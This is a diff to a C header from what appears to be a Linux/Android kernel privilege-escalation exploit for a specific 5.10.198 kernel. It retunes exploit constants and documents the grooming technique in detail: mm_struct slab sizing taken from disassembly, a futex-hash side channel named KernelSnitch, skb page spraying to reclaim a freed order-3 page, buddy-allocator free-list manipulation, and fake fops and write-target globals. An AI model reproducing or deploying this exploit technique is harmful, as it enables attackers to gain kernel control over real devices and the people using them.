@@ -49,16 +49,53 @@
 #define __ASHMEMIOC 0x77
 #define ASHMEM_SET_NAME _IOW(__ASHMEMIOC, 1, char[ASHMEM_NAME_LEN])
 
-#define MM_STRUCT_SZ 0x500
+/* yunluo 5.10.198: mm_cache_init() creates the mm_struct cache with
+ * size = 0x3c0, flags SLAB_HWCACHE_ALIGN|SLAB_PANIC|SLAB_ACCOUNT
+ * (disassembled at 0xffffffc00a483390; note fork_init's 0x1280/0x40 cache
+ * is task_struct, not mm_struct). SLUB picks order 3 (rem 128 bytes,
+ * 34 objects/slab), matching the two leaked mm_struct addresses: both are
+ * slab_base(0x8000) + k*0x3c0 (k=24 and k=28). */
+#define MM_STRUCT_SZ 0x3c0
 #define MM_ORDER 3
 #define MM_PARTIALS 5
 #define CORE 0
-#define KSNITCH_COLLISIONS 4
+/* With a 256-bucket futex table (8 bits per collision) 4 collisions only give
+ * 24 bits of constraint, less than the 25-bit candidate space. 5 collisions
+ * (4 hits = 32 bits) pin the real mm_struct uniquely. */
+#define KSNITCH_COLLISIONS 5
 
 #define ORDER3_SIZE (PAGE_SIZE << MM_ORDER)
 #define PIPE_CANDIDATE_PAGES 8
 #define SKB_SEND_SIZE (ORDER3_SIZE * 2)
-#define SKB_RECLAIM_SENDS 4
+/* After close(memfd_leak) the base order-3 slab page is discarded back to the
+ * buddy allocator, but a single 64KB unix stream send only allocates two
+ * order-3 frag pages. CONFIG_SHUFFLE_PAGE_ALLOCATOR=y is compiled in, so we
+ * cannot rely on LIFO placement; send many 64KB segments (each = 2 order-3
+ * frag pages) to cover the free list. Warmup segments are sent/drained first
+ * so kmalloc-4k (skb linear head) and skbuff_head_cache slab pages are
+ * pre-allocated and the reclaim sends never allocate a new slab page. */
+#define SKB_RECLAIM_SENDS 200
+/* Warmup sent/drained skb segments before freeing the base page. Set to 0:
+ * a successful hit was observed at message #900 (order-3 alloc ~#1000) with
+ * 8 sockets, so the base page sits deep in the UNMOVABLE order-3 free list.
+ * Without warmup, kmalloc-4k allocates new order-3 slab pages during the
+ * reclaim sends; those also hit (object 0 becomes an skb1 linear head, and
+ * skb_buf[0..0xe80) now carries the payload template). 32 sockets x 200
+ * segments = 6400 order-3 frag allocations (~400MB of skb data). */
+#define SKB_WARMUP_SEGS 0
+#define RECLAIM_SOCKETS 32
+/* Extra mm_struct slab pages allocated AFTER post_ctx (physically after the
+ * base page when the slab pages come from one contiguous split). When the
+ * empty base slab is freed, __free_one_page calls buddy_merge_likely(): if the
+ * order-4 buddy (the neighbouring 64KB block) is a free order-4 buddy page the
+ * freed block is queued at the TAIL of the order-3 free list and our order-3
+ * allocations (which take from the head, while split higher-order blocks keep
+ * being pushed to the head) never reach it. Keeping the 64KB block after the
+ * base page occupied by live mm_struct slab pages makes buddy_merge_likely()
+ * false so the base page is queued at the HEAD and the first order-3 alloc
+ * gets it. tail_ctx objects are kept alive via their /proc/pid/mem fds (the
+ * child processes are killed immediately), so those pages stay full. */
+#define TAIL_PAGES 4
 #define FOPS_TABLE_OFF FOPS_OFF
 #define SKB_FRAG_BIAS 0
 
@@ -233,6 +270,7 @@ extern uintptr_t fake_left;
 extern uintptr_t fake_fops;
 extern uintptr_t binwrite_target;
 extern int pselect_custom_write;
+extern volatile int pselect_last_route_signal;
 extern uintptr_t pselect_custom_target;
 extern uintptr_t pselect_custom_value;
 
@@ -410,6 +448,7 @@ pid_t clone_leak_child(void);
 int open_memfd(pid_t child);
 void kill_child(pid_t child);
 void close_reclaim_sockets(void);
+void release_flood_pages(void);
 void setup_kernelsnitch(void);
 int kernelsnitch_collision_count(void);
 int kernelsnitch_collisions_ready(void);
